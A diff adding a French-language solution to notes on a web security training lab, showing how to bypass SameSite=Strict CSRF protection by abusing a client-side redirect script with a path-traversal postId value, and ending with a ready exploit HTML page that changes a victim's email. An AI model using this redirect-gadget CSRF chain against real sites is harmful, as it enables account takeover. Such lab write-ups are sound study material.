@@ -420,9 +420,37 @@ This lab's change email function is vulnerable to CSRF. To solve the lab, perfor
 
 You can log in to your own account using the following credentials: `wiener:peter`
 #### Solution
+1. Login `wiener:peter`. Dans Burp, confirmer que le cookie `session` est bien `SameSite=Strict` dans le Set-Cookie initial. Noter la route cible `POST /my-account/change-email` et le champ caché requis du formulaire : `<input required hidden name='submit' value='1'>`.
 
+2. Preuve que la route accepte un GET avec `submit=1`, en Repeater avec le cookie wiener :
+   ```http
+   GET /my-account/change-email?email=sanity@foo.net&submit=1
+   Cookie: session=<wiener>
+- Sans submit=1 : 400 "Missing parameter: 'submit'".
+- Avec : 302 Location: /my-account?id=wiener, email changé.
+     La route traite donc un GET comme un POST tant que submit=1 est présent.
 
+3. Repérer le gadget de redirection côté client. Visiter un post, cliquer "Post Comment" : on atterrit sur /post/comment/confirmation?postId=<N>. La page charge /resources/js/commentConfirmationRedirect.js et appelle redirectOnConfirmation('/post'). Le script :
+redirectOnConfirmation = (blogPath) => {
+    setTimeout(() => {
+        const url = new URL(window.location);
+        const postId = url.searchParams.get("postId");
+        window.location = blogPath + '/' + postId;
+    }, 3000);
+}
+   La valeur de postId est concaténée brute dans l'URL de redirection, sans échappement de path. On contrôle donc la cible via le paramètre postId.
 
+4. Construire la payload de postId :
+   postId=1/../../my-account/change-email?email=hacker%40attacker-exploit.net%26submit=1
+   - %26 (au lieu de &) empêche que &submit=1 soit interprété comme un deuxième query param de /post/comment/confirmation. Sans ça, searchParams.get("postId") perd submit=1.
+   - Après décodage par searchParams.get, la valeur devient 1/../../my-account/change-email?email=hacker@attacker-exploit.net&submit=1.
+   - window.location = '/post/' + postId donne /post/1/../../my-account/change-email?email=hacker@attacker-exploit.net&submit=1, que le navigateur normalise en /my-account/change-email?email=hacker@attacker-exploit.net&submit=1
+    
+4. Exploit HTML à déposer sur l'exploit server (responseBody) :
+<script>
+    document.location = "https://<lab-id>.web-security-academy.net/post/comment/confirmation?postId=1/../../my-account/change-email?email=hacker%40attacker-exploit.net%26submit=1";
+</script>
+5. Procédure sur l'exploit server : Store, View exploit pour vérifier que l'email de wiener change (chaîne technique validée), puis Deliver exploit to victim.
 
 ## Mes notes
 - 
